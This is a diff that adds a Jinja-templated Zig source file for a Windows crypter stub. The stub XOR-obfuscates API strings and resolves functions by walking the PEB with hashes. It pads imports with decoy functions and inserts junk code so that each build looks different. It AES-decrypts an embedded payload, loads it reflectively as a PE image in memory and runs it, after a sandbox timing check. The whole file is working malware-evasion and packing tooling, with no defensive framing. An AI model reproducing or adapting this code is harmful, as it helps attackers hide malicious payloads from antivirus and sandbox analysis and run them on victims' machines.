@@ -1,0 +1,671 @@
+const std = @import("std");
+
+// --- IAT padding: legitimate Windows API imports ---
+{% for fn in iat_k32 %}
+extern "kernel32" fn {{ fn }}() callconv(.winapi) usize;
+{% endfor %}
+{% for fn in iat_user32 %}
+extern "user32" fn {{ fn }}() callconv(.winapi) usize;
+{% endfor %}
+{% for fn in iat_shell32 %}
+extern "shell32" fn {{ fn }}() callconv(.winapi) usize;
+{% endfor %}
+{% for fn in iat_advapi32 %}
+extern "advapi32" fn {{ fn }}() callconv(.winapi) usize;
+{% endfor %}
+
+extern "kernel32" fn GetSystemTime(st: *anyopaque) callconv(.winapi) void;
+extern "kernel32" fn Sleep(ms: u32) callconv(.winapi) void;
+extern "kernel32" fn GetCommandLineW() callconv(.winapi) [*:0]u16;
+extern "kernel32" fn GetModuleHandleW(name: ?[*:0]const u16) callconv(.winapi) ?*anyopaque;
+extern "kernel32" fn GetStartupInfoW(si: *anyopaque) callconv(.winapi) void;
+extern "kernel32" fn CreateEventA(sa: ?*anyopaque, manual: i32, initial: i32, name: ?[*:0]const u8) callconv(.winapi) ?*anyopaque;
+extern "kernel32" fn WaitForSingleObject(handle: *anyopaque, ms: u32) callconv(.winapi) u32;
+extern "kernel32" fn CloseHandle(handle: *anyopaque) callconv(.winapi) i32;
+
+// --- Unaligned memory access helpers ---
+inline fn {{ sym.ru16 }}(base: [*]const u8, off: usize) u16 {
+    return @as(*align(1) const u16, @ptrCast(base + off)).*;
+}
+inline fn {{ sym.ru32 }}(base: [*]const u8, off: usize) u32 {
+    return @as(*align(1) const u32, @ptrCast(base + off)).*;
+}
+inline fn {{ sym.ru64 }}(base: [*]const u8, off: usize) u64 {
+    return @as(*align(1) const u64, @ptrCast(base + off)).*;
+}
+inline fn {{ sym.rsz }}(base: [*]const u8, off: usize) usize {
+    return @as(*align(1) const usize, @ptrCast(base + off)).*;
+}
+inline fn {{ sym.wu32 }}(base: [*]u8, off: usize, val: u32) void {
+    @as(*align(1) u32, @ptrCast(base + off)).* = val;
+}
+inline fn {{ sym.wu64 }}(base: [*]u8, off: usize, val: u64) void {
+    @as(*align(1) u64, @ptrCast(base + off)).* = val;
+}
+inline fn {{ sym.wsz }}(base: [*]u8, off: usize, val: usize) void {
+    @as(*align(1) usize, @ptrCast(base + off)).* = val;
+}
+
+{% for jfn in junk_functions[:junk_functions|length // 2] %}
+{{ jfn }}
+{% endfor %}
+
+// --- XOR decode ---
+const {{ sym.xk }}: [{{ str_xor_key_len }}]u8 = {{ str_xor_key }};
+
+fn {{ sym.fn_xor_decode }}(out: [*]u8, enc: [*]const u8, len: usize) void {
+{% if loop_styles.xor_decode == "for" %}
+    var i: usize = 0;
+    while (i < len) : (i += 1) {
+        out[i] = enc[i] ^ {{ sym.xk }}[i % {{ str_xor_key_len }}];
+    }
+{% elif loop_styles.xor_decode == "while" %}
+    var i: usize = 0;
+    while (i < len) {
+        out[i] = enc[i] ^ {{ sym.xk }}[i % {{ str_xor_key_len }}];
+        i += 1;
+    }
+{% else %}
+    if (len > 0) {
+        var i: usize = 0;
+        while (true) {
+            out[i] = enc[i] ^ {{ sym.xk }}[i % {{ str_xor_key_len }}];
+            i += 1;
+            if (i >= len) break;
+        }
+    }
+{% endif %}
+}
+
+// --- PEB walking ---
+const H_KERNEL32: u32 = 0x7040ee75;
+const H_LLA: u32 = 0x5fbff0fb;
+const H_GPA: u32 = 0xcf31bb1f;
+
+inline fn {{ sym.fn_peb }}() [*]u8 {
+    return @ptrCast(asm (
+        "mov %gs:0x60, %[ret]"
+        : [ret] "=r" (-> *anyopaque),
+    ));
+}
+
+fn {{ sym.fn_hash_w }}(s: [*]const u16) u32 {
+    var h: u32 = 5381;
+    var p = s;
+    while (p[0] != 0) {
+        var c: u32 = p[0];
+        if (c >= 'A' and c <= 'Z') c += 32;
+        h = ((h << 5) +% h) +% c;
+        p += 1;
+    }
+    return h;
+}
+
+fn {{ sym.fn_get_module }}(hash: u32) ?[*]u8 {
+    const peb = {{ sym.fn_peb }}();
+    const ldr: [*]const u8 = @ptrCast(@as(*align(1) const *anyopaque, @ptrCast(peb + 0x18)).*);
+    const head_addr: usize = @intFromPtr(ldr) + 0x20;
+    var cur: [*]const u8 = @ptrFromInt(@as(*align(1) const usize, @ptrCast(ldr + 0x20)).*);
+    while (@intFromPtr(cur) != head_addr) {
+        const base_val = {{ sym.rsz }}(cur, 0x20);
+        const name_val = {{ sym.rsz }}(cur, 0x50);
+        if (name_val != 0) {
+            const n: [*]const u16 = @ptrFromInt(name_val);
+            if ({{ sym.fn_hash_w }}(n) == hash) {
+                if (base_val != 0) return @ptrFromInt(base_val);
+            }
+        }
+        cur = @ptrFromInt({{ sym.rsz }}(cur, 0));
+    }
+    return null;
+}
+
+fn {{ sym.fn_hash_a }}(s: [*]const u8) u32 {
+    var h: u32 = 5381;
+    var p = s;
+    while (p[0] != 0) {
+        h = ((h << 5) +% h) +% @as(u32, p[0]);
+        p += 1;
+    }
+    return h;
+}
+
+fn {{ sym.fn_get_proc }}(module: [*]u8, hash: u32) ?[*]u8 {
+    if ({{ sym.ru16 }}(module, 0) != 0x5A4D) return null;
+    const nt_off = @as(usize, @intCast(@as(i32, @bitCast({{ sym.ru32 }}(module, 0x3C)))));
+    const nt = module + nt_off;
+    const exp_rva = {{ sym.ru32 }}(nt, 0x88);
+    const exp_size = {{ sym.ru32 }}(nt, 0x8C);
+    if (exp_size == 0) return null;
+    const exp = module + exp_rva;
+    const num_names = {{ sym.ru32 }}(exp, 0x18);
+    const funcs_rva = {{ sym.ru32 }}(exp, 0x1C);
+    const names_rva = {{ sym.ru32 }}(exp, 0x20);
+    const ords_rva = {{ sym.ru32 }}(exp, 0x24);
+
+    var i: u32 = 0;
+    while (i < num_names) : (i += 1) {
+        const name_rva = {{ sym.ru32 }}(module + names_rva, @as(usize, i) * 4);
+        const name = module + name_rva;
+        if ({{ sym.fn_hash_a }}(name) == hash) {
+            const ord = {{ sym.ru16 }}(module + ords_rva, @as(usize, i) * 2);
+            const func_rva = {{ sym.ru32 }}(module + funcs_rva, @as(usize, ord) * 4);
+            if (func_rva >= exp_rva and func_rva < exp_rva + exp_size) return null;
+            return module + func_rva;
+        }
+    }
+    return null;
+}
+
+// --- Function pointer types ---
+const FnLLA = *const fn ([*:0]const u8) callconv(.winapi) ?[*]u8;
+const FnGPA = *const fn ([*]u8, [*:0]const u8) callconv(.winapi) ?[*]u8;
+const FnVA = *const fn (?[*]u8, usize, u32, u32) callconv(.winapi) ?[*]u8;
+const FnVP = *const fn ([*]u8, usize, u32, *u32) callconv(.winapi) i32;
+const FnVF = *const fn (?[*]u8, usize, u32) callconv(.winapi) i32;
+const FnFIC = *const fn (?*anyopaque, ?[*]u8, usize) callconv(.winapi) i32;
+const FnQPC = *const fn (*i64) callconv(.winapi) i32;
+const FnQPF = *const fn (*i64) callconv(.winapi) i32;
+const FnEP = *const fn (u32) callconv(.winapi) noreturn;
+const FnRAFT = *const fn ([*]u8, u32, u64) callconv(.winapi) u8;
+
+var {{ sym.p_lla }}: ?FnLLA = null;
+var {{ sym.p_gpa }}: ?FnGPA = null;
+var {{ sym.p_va }}: ?FnVA = null;
+var {{ sym.p_vp }}: ?FnVP = null;
+var {{ sym.p_vf }}: ?FnVF = null;
+var {{ sym.p_fic }}: ?FnFIC = null;
+var {{ sym.p_qpc }}: ?FnQPC = null;
+var {{ sym.p_qpf }}: ?FnQPF = null;
+var {{ sym.p_ep }}: ?FnEP = null;
+var {{ sym.p_raft }}: ?FnRAFT = null;
+
+// --- Encrypted API strings ---
+const {{ sym.es_va }}: [{{ enc_str_lens.virtual_alloc }}]u8 = {{ enc_strings.virtual_alloc }};
+const {{ sym.es_vp }}: [{{ enc_str_lens.virtual_protect }}]u8 = {{ enc_strings.virtual_protect }};
+const {{ sym.es_vf }}: [{{ enc_str_lens.virtual_free }}]u8 = {{ enc_strings.virtual_free }};
+const {{ sym.es_fic }}: [{{ enc_str_lens.flush_icache }}]u8 = {{ enc_strings.flush_icache }};
+const {{ sym.es_qpc_s }}: [{{ enc_str_lens.qpc }}]u8 = {{ enc_strings.qpc }};
+const {{ sym.es_qpf_s }}: [{{ enc_str_lens.qpf }}]u8 = {{ enc_strings.qpf }};
+const {{ sym.es_ep_s }}: [{{ enc_str_lens.exit_process }}]u8 = {{ enc_strings.exit_process }};
+const {{ sym.es_raft_s }}: [{{ enc_str_lens.rtl_add_ft }}]u8 = {{ enc_strings.rtl_add_ft }};
+const {{ sym.es_bc }}: [{{ enc_str_lens.bcrypt_dll }}]u8 = {{ enc_strings.bcrypt_dll }};
+const {{ sym.es_bco }}: [{{ enc_str_lens.open_alg }}]u8 = {{ enc_strings.open_alg }};
+const {{ sym.es_bcs }}: [{{ enc_str_lens.set_prop }}]u8 = {{ enc_strings.set_prop }};
+const {{ sym.es_bcg }}: [{{ enc_str_lens.gen_key }}]u8 = {{ enc_strings.gen_key }};
+const {{ sym.es_bcd }}: [{{ enc_str_lens.decrypt }}]u8 = {{ enc_strings.decrypt }};
+const {{ sym.es_bck }}: [{{ enc_str_lens.destroy_key }}]u8 = {{ enc_strings.destroy_key }};
+const {{ sym.es_bcc }}: [{{ enc_str_lens.close_alg }}]u8 = {{ enc_strings.close_alg }};
+const {{ sym.es_aes }}: [{{ enc_str_lens.w_aes }}]u8 = {{ enc_strings.w_aes }};
+const {{ sym.es_cm }}: [{{ enc_str_lens.w_chain_mode }}]u8 = {{ enc_strings.w_chain_mode }};
+const {{ sym.es_cbc }}: [{{ enc_str_lens.w_chain_cbc }}]u8 = {{ enc_strings.w_chain_cbc }};
+
+// --- API resolution ---
+fn {{ sym.fn_resolve }}() bool {
+    const k32 = {{ sym.fn_get_module }}(H_KERNEL32) orelse return false;
+    const lla_raw = {{ sym.fn_get_proc }}(k32, H_LLA) orelse return false;
+    const gpa_raw = {{ sym.fn_get_proc }}(k32, H_GPA) orelse return false;
+    {{ sym.p_lla }} = @ptrCast(lla_raw);
+    {{ sym.p_gpa }} = @ptrCast(gpa_raw);
+    const lla = {{ sym.p_lla }}.?;
+    const gpa = {{ sym.p_gpa }}.?;
+
+    var buf: [40]u8 = undefined;
+
+    {{ sym.fn_xor_decode }}(&buf, &{{ sym.es_va }}, {{ enc_str_lens.virtual_alloc }});
+    {{ sym.p_va }} = @ptrCast(gpa(k32, @ptrCast(&buf)) orelse return false);
+
+    {{ sym.fn_xor_decode }}(&buf, &{{ sym.es_vp }}, {{ enc_str_lens.virtual_protect }});
+    {{ sym.p_vp }} = @ptrCast(gpa(k32, @ptrCast(&buf)) orelse return false);
+
+    {{ sym.fn_xor_decode }}(&buf, &{{ sym.es_vf }}, {{ enc_str_lens.virtual_free }});
+    {{ sym.p_vf }} = @ptrCast(gpa(k32, @ptrCast(&buf)) orelse return false);
+
+    {{ sym.fn_xor_decode }}(&buf, &{{ sym.es_fic }}, {{ enc_str_lens.flush_icache }});
+    if (gpa(k32, @ptrCast(&buf))) |p| {
+        {{ sym.p_fic }} = @ptrCast(p);
+    }
+
+    {{ sym.fn_xor_decode }}(&buf, &{{ sym.es_raft_s }}, {{ enc_str_lens.rtl_add_ft }});
+    if (gpa(k32, @ptrCast(&buf))) |p| {
+        {{ sym.p_raft }} = @ptrCast(p);
+    } else {
+        {{ sym.fn_xor_decode }}(&buf, &{{ sym.es_bc }}, {{ enc_str_lens.bcrypt_dll }});
+        buf[6] = 'n';
+        buf[7] = 't';
+        buf[8] = 'd';
+        buf[9] = 'l';
+        buf[10] = 'l';
+        buf[11] = '.';
+        buf[12] = 'd';
+        buf[13] = 'l';
+        buf[14] = 'l';
+        buf[15] = 0;
+        if (lla(@ptrCast(buf[6..].ptr))) |ntdll| {
+            {{ sym.fn_xor_decode }}(&buf, &{{ sym.es_raft_s }}, {{ enc_str_lens.rtl_add_ft }});
+            if (gpa(ntdll, @ptrCast(&buf))) |p| {
+                {{ sym.p_raft }} = @ptrCast(p);
+            }
+        }
+    }
+
+    {{ sym.fn_xor_decode }}(&buf, &{{ sym.es_qpc_s }}, {{ enc_str_lens.qpc }});
+    if (gpa(k32, @ptrCast(&buf))) |p| {
+        {{ sym.p_qpc }} = @ptrCast(p);
+    }
+
+    {{ sym.fn_xor_decode }}(&buf, &{{ sym.es_qpf_s }}, {{ enc_str_lens.qpf }});
+    if (gpa(k32, @ptrCast(&buf))) |p| {
+        {{ sym.p_qpf }} = @ptrCast(p);
+    }
+
+    {{ sym.fn_xor_decode }}(&buf, &{{ sym.es_ep_s }}, {{ enc_str_lens.exit_process }});
+    {{ sym.p_ep }} = @ptrCast(gpa(k32, @ptrCast(&buf)) orelse return false);
+
+    return true;
+}
+
+{% for jfn in junk_functions[junk_functions|length // 2:] %}
+{{ jfn }}
+{% endfor %}
+
+// --- BCrypt AES-CBC decrypt ---
+const FnBCOpenAlg = *const fn (*?*anyopaque, [*]const u8, ?[*]const u8, u32) callconv(.winapi) i32;
+const FnBCSetProp = *const fn (*anyopaque, [*]const u8, [*]u8, u32, u32) callconv(.winapi) i32;
+const FnBCGenKey = *const fn (*anyopaque, *?*anyopaque, ?[*]u8, u32, [*]u8, u32, u32) callconv(.winapi) i32;
+const FnBCDecrypt = *const fn (*anyopaque, [*]u8, u32, ?*anyopaque, [*]u8, u32, ?[*]u8, u32, *u32, u32) callconv(.winapi) i32;
+const FnBCDestroyKey = *const fn (*anyopaque) callconv(.winapi) i32;
+const FnBCCloseAlg = *const fn (*anyopaque, u32) callconv(.winapi) i32;
+
+fn {{ sym.fn_decrypt }}(ct: [*]u8, ct_len: u32, out_len: *u32) ?[*]u8 {
+    const lla = {{ sym.p_lla }} orelse return null;
+    const gpa = {{ sym.p_gpa }} orelse return null;
+    const va = {{ sym.p_va }} orelse return null;
+    const vf = {{ sym.p_vf }} orelse return null;
+
+    var s0: [{{ enc_str_lens.bcrypt_dll }}]u8 = undefined;
+    {{ sym.fn_xor_decode }}(&s0, &{{ sym.es_bc }}, {{ enc_str_lens.bcrypt_dll }});
+
+    const hbc: [*]u8 = lla(@ptrCast(&s0)) orelse return null;
+
+    var s1: [{{ enc_str_lens.open_alg }}]u8 = undefined;
+    {{ sym.fn_xor_decode }}(&s1, &{{ sym.es_bco }}, {{ enc_str_lens.open_alg }});
+    var s2: [{{ enc_str_lens.set_prop }}]u8 = undefined;
+    {{ sym.fn_xor_decode }}(&s2, &{{ sym.es_bcs }}, {{ enc_str_lens.set_prop }});
+    var s3: [{{ enc_str_lens.gen_key }}]u8 = undefined;
+    {{ sym.fn_xor_decode }}(&s3, &{{ sym.es_bcg }}, {{ enc_str_lens.gen_key }});
+    var s4: [{{ enc_str_lens.decrypt }}]u8 = undefined;
+    {{ sym.fn_xor_decode }}(&s4, &{{ sym.es_bcd }}, {{ enc_str_lens.decrypt }});
+    var s5: [{{ enc_str_lens.destroy_key }}]u8 = undefined;
+    {{ sym.fn_xor_decode }}(&s5, &{{ sym.es_bck }}, {{ enc_str_lens.destroy_key }});
+    var s6: [{{ enc_str_lens.close_alg }}]u8 = undefined;
+    {{ sym.fn_xor_decode }}(&s6, &{{ sym.es_bcc }}, {{ enc_str_lens.close_alg }});
+
+    const fnOpen: FnBCOpenAlg = @ptrCast(gpa(hbc, @ptrCast(&s1)) orelse return null);
+    const fnSetProp: FnBCSetProp = @ptrCast(gpa(hbc, @ptrCast(&s2)) orelse return null);
+    const fnGenKey: FnBCGenKey = @ptrCast(gpa(hbc, @ptrCast(&s3)) orelse return null);
+    const fnDec: FnBCDecrypt = @ptrCast(gpa(hbc, @ptrCast(&s4)) orelse return null);
+    const fnDestroy: FnBCDestroyKey = @ptrCast(gpa(hbc, @ptrCast(&s5)) orelse return null);
+    const fnClose: FnBCCloseAlg = @ptrCast(gpa(hbc, @ptrCast(&s6)) orelse return null);
+
+    var hAlg: ?*anyopaque = null;
+    var hKey: ?*anyopaque = null;
+
+    var ws_aes: [{{ enc_str_lens.w_aes }}]u8 = undefined;
+    {{ sym.fn_xor_decode }}(&ws_aes, &{{ sym.es_aes }}, {{ enc_str_lens.w_aes }});
+    var ws_cm: [{{ enc_str_lens.w_chain_mode }}]u8 = undefined;
+    {{ sym.fn_xor_decode }}(&ws_cm, &{{ sym.es_cm }}, {{ enc_str_lens.w_chain_mode }});
+    var ws_cbc: [{{ enc_str_lens.w_chain_cbc }}]u8 = undefined;
+    {{ sym.fn_xor_decode }}(&ws_cbc, &{{ sym.es_cbc }}, {{ enc_str_lens.w_chain_cbc }});
+
+    if (fnOpen(&hAlg, @ptrCast(&ws_aes), null, 0) != 0) return null;
+    _ = fnSetProp(hAlg.?, @ptrCast(&ws_cm), &ws_cbc, ws_cbc.len, 0);
+
+    if (fnGenKey(hAlg.?, &hKey, null, 0, &{{ sym.var_key }}, 32, 0) != 0) {
+        _ = fnClose(hAlg.?, 0);
+        return null;
+    }
+
+    var pt_len: u32 = 0;
+    var iv_copy: [16]u8 = {{ sym.var_iv }};
+    _ = fnDec(hKey.?, ct, ct_len, null, &iv_copy, 16, null, 0, &pt_len, 1);
+
+    const pt: [*]u8 = va(null, pt_len, 0x3000, 0x04) orelse {
+        _ = fnDestroy(hKey.?);
+        _ = fnClose(hAlg.?, 0);
+        return null;
+    };
+
+    iv_copy = {{ sym.var_iv }};
+    if (fnDec(hKey.?, ct, ct_len, null, &iv_copy, 16, pt, pt_len, &pt_len, 1) != 0) {
+        _ = vf(pt, 0, 0x8000);
+        _ = fnDestroy(hKey.?);
+        _ = fnClose(hAlg.?, 0);
+        return null;
+    }
+
+    out_len.* = pt_len;
+    _ = fnDestroy(hKey.?);
+    _ = fnClose(hAlg.?, 0);
+
+    @memset(&{{ sym.var_key }}, 0);
+    @memset(&{{ sym.var_iv }}, 0);
+
+    return pt;
+}
+
+// --- Payload data ---
+var {{ sym.var_payload }}: [{{ encrypted_payload_len }}]u8 = {{ encrypted_payload }};
+var {{ sym.var_key }}: [32]u8 = {{ aes_key }};
+var {{ sym.var_iv }}: [16]u8 = {{ aes_iv }};
+const {{ sym.var_flatten_key }}: [{{ flatten_key_len }}]u8 = {{ flatten_key }};
+
+fn {{ sym.fn_unflatten }}() void {
+    const actual_len = {{ sym.var_payload }}.len / 2;
+{% if loop_styles.unflatten == "for" %}
+    var i: usize = 0;
+    while (i < actual_len) : (i += 1) {
+        {{ sym.var_payload }}[i] = {{ sym.var_payload }}[i * 2] ^ {{ sym.var_flatten_key }}[i % {{ flatten_key_len }}];
+    }
+{% elif loop_styles.unflatten == "while" %}
+    var i: usize = 0;
+    while (i < actual_len) {
+        {{ sym.var_payload }}[i] = {{ sym.var_payload }}[i * 2] ^ {{ sym.var_flatten_key }}[i % {{ flatten_key_len }}];
+        i += 1;
+    }
+{% else %}
+    if (actual_len > 0) {
+        var i: usize = 0;
+        while (true) {
+            {{ sym.var_payload }}[i] = {{ sym.var_payload }}[i * 2] ^ {{ sym.var_flatten_key }}[i % {{ flatten_key_len }}];
+            i += 1;
+            if (i >= actual_len) break;
+        }
+    }
+{% endif %}
+}
+
+// --- Relocation processing ---
+fn {{ sym.fn_reloc }}(base: [*]u8, reloc_rva: usize, reloc_size: usize, delta: usize) void {
+    var off: usize = 0;
+    while (off < reloc_size) {
+        const block_va = {{ sym.ru32 }}(base + reloc_rva + off, 0);
+        const block_sz = {{ sym.ru32 }}(base + reloc_rva + off, 4);
+        if (block_sz < 8 or block_va == 0) break;
+        const cnt = (block_sz - 8) / 2;
+        var j: usize = 0;
+{% if loop_styles.reloc == "for" %}
+        while (j < cnt) : (j += 1) {
+{% else %}
+        while (j < cnt) {
+{% endif %}
+            const entry = {{ sym.ru16 }}(base + reloc_rva + off + 8, j * 2);
+            const rtype = entry >> 12;
+            const roff = @as(usize, entry & 0xFFF);
+            if (rtype == 10) {
+                const p = base + block_va + roff;
+                {{ sym.wsz }}(p, 0, {{ sym.rsz }}(p, 0) +% delta);
+            } else if (rtype == 3) {
+                const p = base + block_va + roff;
+                {{ sym.wu32 }}(p, 0, {{ sym.ru32 }}(p, 0) +% @as(u32, @truncate(delta)));
+            }
+{% if loop_styles.reloc != "for" %}
+            j += 1;
+{% endif %}
+        }
+        off += block_sz;
+    }
+}
+
+// --- Import processing ---
+fn {{ sym.fn_import }}(base: [*]u8, import_rva: usize) void {
+    const lla = {{ sym.p_lla }} orelse return;
+    const gpa = {{ sym.p_gpa }} orelse return;
+
+    var imp_off: usize = 0;
+    while (true) {
+        const desc = base + import_rva + imp_off;
+        const name_rva = {{ sym.ru32 }}(desc, 12);
+        const ilt_rva = {{ sym.ru32 }}(desc, 0);
+        const ft_rva = {{ sym.ru32 }}(desc, 16);
+        if (name_rva == 0 and ilt_rva == 0 and ft_rva == 0) break;
+        imp_off += 20;
+
+        const dll_name: [*:0]const u8 = @ptrCast(base + name_rva);
+        const hDll: [*]u8 = lla(dll_name) orelse continue;
+
+        const lookup_rva = if (ilt_rva != 0) ilt_rva else ft_rva;
+        if (lookup_rva == 0) continue;
+
+        var idx: usize = 0;
+        while (true) {
+            const orig_val = {{ sym.rsz }}(base + lookup_rva, idx * @sizeOf(usize));
+            if (orig_val == 0) break;
+
+            var func: ?[*]u8 = null;
+            const ordinal_flag: usize = @as(usize, 1) << (@bitSizeOf(usize) - 1);
+            if (orig_val & ordinal_flag != 0) {
+                const ordinal: u16 = @truncate(orig_val);
+                func = gpa(hDll, @ptrFromInt(@as(usize, ordinal)));
+            } else {
+                const hint_rva = orig_val & 0x7FFFFFFF;
+                const fname: [*:0]const u8 = @ptrCast(base + hint_rva + 2);
+                func = gpa(hDll, fname);
+            }
+
+            {{ sym.wsz }}(base + ft_rva, idx * @sizeOf(usize), @intFromPtr(func));
+            idx += 1;
+        }
+    }
+}
+
+// --- PE loader ---
+fn {{ sym.fn_load }}(pd: [*]u8, ps: usize) i32 {
+    _ = ps;
+    if ({{ sym.ru16 }}(pd, 0) != 0x5A4D) return -1;
+    const nt_off = @as(usize, @intCast(@as(i32, @bitCast({{ sym.ru32 }}(pd, 0x3C)))));
+    const nt = pd + nt_off;
+    if ({{ sym.ru32 }}(nt, 0) != 0x4550) return -1;
+
+    const num_sections = {{ sym.ru16 }}(nt, 6);
+    const size_of_opt = {{ sym.ru16 }}(nt, 20);
+    const file_chars = {{ sym.ru16 }}(nt, 22);
+    const image_base = {{ sym.ru64 }}(nt, 0x30);
+    const size_of_image = {{ sym.ru32 }}(nt, 0x50);
+    const size_of_headers = {{ sym.ru32 }}(nt, 0x54);
+    const entry_rva = {{ sym.ru32 }}(nt, 0x28);
+
+    const va = {{ sym.p_va }} orelse return -1;
+    const vp = {{ sym.p_vp }} orelse return -1;
+
+    var base: [*]u8 = va(@ptrFromInt(image_base), size_of_image, 0x3000, 0x04) orelse
+        va(null, size_of_image, 0x3000, 0x04) orelse return -1;
+
+    @memcpy(base[0..size_of_headers], pd[0..size_of_headers]);
+
+    const sec_base = nt + 24 + @as(usize, size_of_opt);
+{% if loop_styles.section_copy == "for" %}
+    {
+        var i: u16 = 0;
+        while (i < num_sections) : (i += 1) {
+            const sec = sec_base + @as(usize, i) * 40;
+            const raw_sz = {{ sym.ru32 }}(sec, 16);
+            if (raw_sz == 0) continue;
+            const sec_va = {{ sym.ru32 }}(sec, 12);
+            const raw_ptr = {{ sym.ru32 }}(sec, 20);
+            @memcpy(base[sec_va..][0..raw_sz], pd[raw_ptr..][0..raw_sz]);
+        }
+    }
+{% else %}
+    {
+        var i: u16 = 0;
+        while (i < num_sections) {
+            const sec = sec_base + @as(usize, i) * 40;
+            const raw_sz = {{ sym.ru32 }}(sec, 16);
+            if (raw_sz != 0) {
+                const sec_va = {{ sym.ru32 }}(sec, 12);
+                const raw_ptr = {{ sym.ru32 }}(sec, 20);
+                @memcpy(base[sec_va..][0..raw_sz], pd[raw_ptr..][0..raw_sz]);
+            }
+            i += 1;
+        }
+    }
+{% endif %}
+
+    const mapped_nt = base + nt_off;
+    const delta = @intFromPtr(base) -% image_base;
+
+    if (delta != 0) {
+        const reloc_rva = {{ sym.ru32 }}(mapped_nt, 0xB0);
+        const reloc_size = {{ sym.ru32 }}(mapped_nt, 0xB4);
+        if (reloc_size > 0) {
+            {{ sym.fn_reloc }}(base, reloc_rva, reloc_size, delta);
+        }
+    }
+
+    const import_rva = {{ sym.ru32 }}(mapped_nt, 0x90);
+    const import_size = {{ sym.ru32 }}(mapped_nt, 0x94);
+    if (import_size > 0) {
+        {{ sym.fn_import }}(base, import_rva);
+    }
+
+    {{ sym.wu64 }}(mapped_nt, 0x30, @intFromPtr(base));
+
+    {
+        const msec = mapped_nt + 24 + @as(usize, size_of_opt);
+        var i: u16 = 0;
+        while (i < num_sections) : (i += 1) {
+            const sec = msec + @as(usize, i) * 40;
+            const sec_va = {{ sym.ru32 }}(sec, 12);
+            const vsize = {{ sym.ru32 }}(sec, 8);
+            const raw_sz = {{ sym.ru32 }}(sec, 16);
+            const chars = {{ sym.ru32 }}(sec, 36);
+            const prot: u32 = blk: {
+                const exec = (chars & 0x20000000) != 0;
+                const write = (chars & 0x80000000) != 0;
+                if (exec and write) break :blk 0x40;
+                if (exec) break :blk 0x20;
+                if (write) break :blk 0x04;
+                break :blk 0x02;
+            };
+            var old: u32 = 0;
+            const sz: usize = if (vsize != 0) vsize else raw_sz;
+            _ = vp(base + sec_va, sz, prot, &old);
+        }
+    }
+
+    {
+        var old: u32 = 0;
+        _ = vp(base, size_of_headers, 0x02, &old);
+    }
+
+    if ({{ sym.p_fic }}) |fic| {
+        _ = fic(@ptrFromInt(@as(usize, @bitCast(@as(isize, -1)))), base, size_of_image);
+    }
+
+    {
+        const exc_rva = {{ sym.ru32 }}(mapped_nt, 0xA0);
+        const exc_size = {{ sym.ru32 }}(mapped_nt, 0xA4);
+        if (exc_size > 0) {
+            if ({{ sym.p_raft }}) |raft| {
+                _ = raft(base + exc_rva, exc_size / 12, @intFromPtr(base));
+            }
+        }
+    }
+
+    {
+        const tls_rva = {{ sym.ru32 }}(mapped_nt, 0xD0);
+        const tls_size = {{ sym.ru32 }}(mapped_nt, 0xD4);
+        if (tls_size > 0) {
+            const tls = base + tls_rva;
+            const cb_va = {{ sym.rsz }}(tls, 0x18);
+            if (cb_va != 0) {
+                var cb_ptr: [*]const usize = @ptrFromInt(cb_va);
+                while (cb_ptr[0] != 0) {
+                    const cb: *const fn (*anyopaque, u32, ?*anyopaque) callconv(.winapi) void = @ptrFromInt(cb_ptr[0]);
+                    cb(@ptrCast(base), 1, null);
+                    cb_ptr += 1;
+                }
+            }
+        }
+    }
+
+    const entry: [*]u8 = base + entry_rva;
+    if (file_chars & 0x2000 != 0) {
+        const dm: *const fn (*anyopaque, u32, ?*anyopaque) callconv(.winapi) i32 = @ptrCast(entry);
+        _ = dm(@ptrCast(base), 1, null);
+    } else {
+        const ep: *const fn () callconv(.winapi) void = @ptrCast(@alignCast(entry));
+        ep();
+    }
+
+    return 0;
+}
+
+{% if crypter_sleep_check %}
+// --- Sandbox timing check ---
+fn {{ sym.fn_sleep_check }}() bool {
+    const qpc = {{ sym.p_qpc }} orelse return true;
+    const qpf = {{ sym.p_qpf }} orelse return true;
+
+    var freq: i64 = 0;
+    _ = qpf(&freq);
+
+    var t1: i64 = 0;
+    var t2: i64 = 0;
+    _ = qpc(&t1);
+
+    var sink: u64 = {{ compute_pattern.init }};
+    var i: u32 = 0;
+    while (i < {{ compute_pattern.iters }}) : (i += 1) {
+        {{ compute_pattern.body }}
+    }
+    if (sink == 0) return false;
+
+    _ = qpc(&t2);
+    const compute_ms = @divTrunc((t2 - t1) * 1000, freq);
+    if (compute_ms < 5) return false;
+
+    const hEvt = CreateEventA(null, 1, 0, null);
+    if (hEvt) |evt| {
+        _ = qpc(&t1);
+        _ = WaitForSingleObject(evt, 2000);
+        _ = qpc(&t2);
+        _ = CloseHandle(evt);
+        const wait_ms = @divTrunc((t2 - t1) * 1000, freq);
+        if (wait_ms < 1000) return false;
+    }
+
+    return true;
+}
+{% endif %}
+
+// --- Entry point ---
+pub fn main() void {
+    var st: [16]u8 = undefined;
+    GetSystemTime(&st);
+    _ = GetCommandLineW();
+    _ = GetModuleHandleW(null);
+    var si: [104]u8 = undefined;
+    GetStartupInfoW(&si);
+    Sleep(1000);
+
+    if (!{{ sym.fn_resolve }}()) return;
+
+{% if crypter_sleep_check %}
+    if (!{{ sym.fn_sleep_check }}()) {
+        {{ sym.p_ep }}.?(0);
+    }
+{% endif %}
+
+    {{ sym.fn_unflatten }}();
+
+    var pt_len: u32 = 0;
+    const pe = {{ sym.fn_decrypt }}(&{{ sym.var_payload }}, {{ encrypted_payload_len }} / 2, &pt_len) orelse {
+        {{ sym.p_ep }}.?(0);
+    };
+
+    _ = {{ sym.fn_load }}(pe, pt_len);
+
+    {{ sym.p_ep }}.?(0);
+}
